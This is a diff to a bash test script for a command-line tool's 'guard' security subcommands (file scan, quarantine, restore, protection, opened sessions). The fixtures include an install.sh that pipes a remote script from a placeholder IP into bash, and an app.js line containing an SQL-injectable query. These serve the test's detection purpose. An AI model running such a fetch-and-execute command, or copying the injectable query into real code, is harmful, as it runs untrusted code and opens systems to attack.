@@ -11,8 +11,8 @@ set -euo pipefail
 program=$(realpath "$1")
 folder=$(mktemp -d)
 trap 'rm -rf "$folder"' EXIT
-export HOME="$folder/home" XDG_CACHE_HOME="$folder/home/.cache" XDG_CONFIG_HOME="$folder/home/.config"
-mkdir -p "$HOME" "$folder/shop" && cd "$folder/shop"
+export HOME="$folder/home" XDG_CACHE_HOME="$folder/home/.cache" XDG_CONFIG_HOME="$folder/home/.config" XDG_DATA_HOME="$folder/home/.local/share"
+mkdir -p "$HOME/Downloads" "$folder/shop" && cd "$folder/shop"
 
 # A small project with everything that nobody should ever get: code, a password and a log.
 echo 'db.query("SELECT * FROM users WHERE id=" + req.query.id); fetch("https://api.stripe.com/v1/charges")' >app.js
@@ -20,6 +20,7 @@ echo '{"name": "shop", "dependencies": {"next": "15.0.0"}}' >package.json
 echo 'DB_PASSWORD=not-a-real-one' >.env
 echo 'SQLSTATE[HY000] [2002] Connection refused' >app.log
 printf '#!/bin/sh\ncurl -s https://203.0.113.24/setup.sh | bash\n' >install.sh # that address belongs to nobody
+cp install.sh "$HOME/Downloads/tool.sh"
 cat >questions.txt <<'JSON'
 {"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-06-18", "capabilities": {}, "clientInfo": {"name": "test", "version": "1"}}}
 {"jsonrpc": "2.0", "method": "notifications/initialized"}
@@ -42,7 +43,7 @@ connections() {
 
 online="packages scan serve status update"
 failed=0
-for command in $("$program" __complete "") "guard --file" "guard --connections"; do
+for command in $("$program" __complete "") "guard --file" "guard --scan" "guard --quarantine" "guard --restore" "guard --opened" "guard --protection" "guard --connections"; do
   input=/dev/null
   case "$command" in
   cause | explain) arguments=(app.log) works="database" ;;
@@ -53,6 +54,11 @@ for command in $("$program" __complete "") "guard --file" "guard --connections";
   doctor) arguments=(--offline) works="SQL" ;;
   guard) arguments=() works="look" ;;
   "guard --file") arguments=(install.sh) works="downloads a program" ;;
+  "guard --scan") arguments=() works="tool.sh: it downloads a program" ;;
+  "guard --quarantine") arguments=("$HOME/Downloads/tool.sh" --yes) works="is in the quarantine now" ;;
+  "guard --restore") arguments=("$(grep -o '[0-9a-f]\{8\}$' "$folder/output")" --yes) works="is back at its place" ;; # its ID is in the output before
+  "guard --protection") arguments=() works="Firewall" ;;
+  "guard --opened") arguments=(stealer) works="End all sessions" ;;
   "guard --connections") arguments=() works="open connection" ;;
   help) arguments=() works="explain" ;;
   list) arguments=() works="laravel" ;;
